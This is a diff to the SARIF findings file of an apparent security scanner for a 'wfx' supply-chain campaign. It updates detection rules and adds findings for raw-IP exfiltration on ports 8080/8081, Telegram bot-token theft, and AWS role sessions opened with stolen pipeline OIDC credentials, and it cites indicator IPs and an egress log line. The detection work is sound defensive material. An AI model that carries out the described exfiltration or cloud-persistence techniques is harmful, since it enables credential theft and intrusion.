@@ -9182,11 +9651,11 @@
                 "text": "Generic exfiltration pattern"
               },
               "fullDescription": {
-                "text": "Raw IP on port 8080, or a POST of a gzip tarball to /exfil."
+                "text": "Raw IP on port 8080 or 8081, or a POST of a gzip tarball to /exfil."
               },
               "help": {
-                "text": "Network IOCs: Raw IP on port 8080, or a POST of a gzip tarball to /exfil.",
-                "markdown": "**Network IOCs** - Raw IP on port 8080, or a POST of a gzip tarball to /exfil."
+                "text": "Network IOCs: Raw IP on port 8080 or 8081, or a POST of a gzip tarball to /exfil.",
+                "markdown": "**Network IOCs** - Raw IP on port 8080 or 8081, or a POST of a gzip tarball to /exfil."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -9286,11 +9755,11 @@
                 "text": "Telegram bot tokens"
               },
               "fullDescription": {
-                "text": "Bot-token pattern (masked to first/last 4); unknown bot -> HIGH."
+                "text": "Bot-token pattern (masked to first/last 4); a campaign bot id -> CRITICAL, unknown bot -> HIGH."
               },
               "help": {
-                "text": "Telegram exfiltration: Bot-token pattern (masked to first/last 4); unknown bot -> HIGH.",
-                "markdown": "**Telegram exfiltration** - Bot-token pattern (masked to first/last 4); unknown bot -> HIGH."
+                "text": "Telegram exfiltration: Bot-token pattern (masked to first/last 4); a campaign bot id -> CRITICAL, unknown bot -> HIGH.",
+                "markdown": "**Telegram exfiltration** - Bot-token pattern (masked to first/last 4); a campaign bot id -> CRITICAL, unknown bot -> HIGH."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -9302,7 +9771,7 @@
                   "wfx-campaign",
                   "module-5"
                 ],
-                "security-severity": "8.0"
+                "security-severity": "9.5"
               }
             },
             {
@@ -9598,11 +10067,11 @@
                 "text": "AWS role assumption from pipeline OIDC"
               },
               "fullDescription": {
-                "text": "AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects."
+                "text": "AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects, and AWS role sessions named wfx-<pid>."
               },
               "help": {
-                "text": "Cloud persistence: AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects.",
-                "markdown": "**Cloud persistence** - AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects."
+                "text": "Cloud persistence: AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects, and AWS role sessions named wfx-<pid>.",
+                "markdown": "**Cloud persistence** - AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects, and AWS role sessions named wfx-<pid>."
               },
               "defaultConfiguration": {
                 "level": "error"
@@ -9614,7 +10083,7 @@
                   "wfx-campaign",
                   "module-7"
                 ],
-                "security-severity": "8.0"
+                "security-severity": "9.5"
               }
             },
             {
@@ -10197,6 +10666,31 @@
           ]
         },
         {
+          "ruleId": "M7.3",
+          "level": "error",
+          "message": {
+            "text": "AWS role session 'wfx-4242' on role deploy - campaign session naming - Events AssumeRole, ListBuckets from 194.150.166.244, 20.1.2.3, first 2026-11-15T03:10:00Z. The wfx payload names the AWS sessions it opens with stolen pipeline credentials wfx-<pid>."
+          },
+          "partialFingerprints": {
+            "wfxLoot/v1": "8f92dde8dc711bac"
+          },
+          "properties": {
+            "severity": "critical",
+            "source": "CloudTrail cloudtrail.json",
+            "time": "2026-11-15T03:10:00Z"
+          },
+          "locations": [
+            {
+              "logicalLocations": [
+                {
+                  "fullyQualifiedName": "environment",
+                  "kind": "module"
+                }
+              ]
+            }
+          ]
+        },
+        {
           "ruleId": "M7.4",
           "level": "error",
           "message": {
@@ -10507,6 +11001,32 @@
             "severity": "high",
             "source": "Azure DevOps service hooks (acme)",
             "time": "2026-11-15T03:11:00Z"
+          },
+          "locations": [
+            {
+              "logicalLocations": [
+                {
+                  "fullyQualifiedName": "environment",
+                  "kind": "module"
+                }
+              ]
+            }
+          ]
+        },
+        {
+          "ruleId": "M4.3",
+          "level": "warning",
+          "message": {
+            "text": "Egress to raw IP 45.33.32[.]156 on port 8081 - Generic wfx exfil shape (raw IP, port 8080/8081). Verify the destination. 1 matching line(s)."
+          },
+          "partialFingerprints": {
+            "wfxLoot/v1": "7d05310723b4abcf"
+          },
+          "properties": {
+            "severity": "medium",
+            "source": "egress log egress.log",
+            "time": "2026-11-15T03:00:12Z",
+            "evidence": "2026-11-15T03:00:12Z agent-7 ALLOW tcp 45.33.32[.]156:8081 POST /upload bytes=4096"
           },
           "locations": [
             {
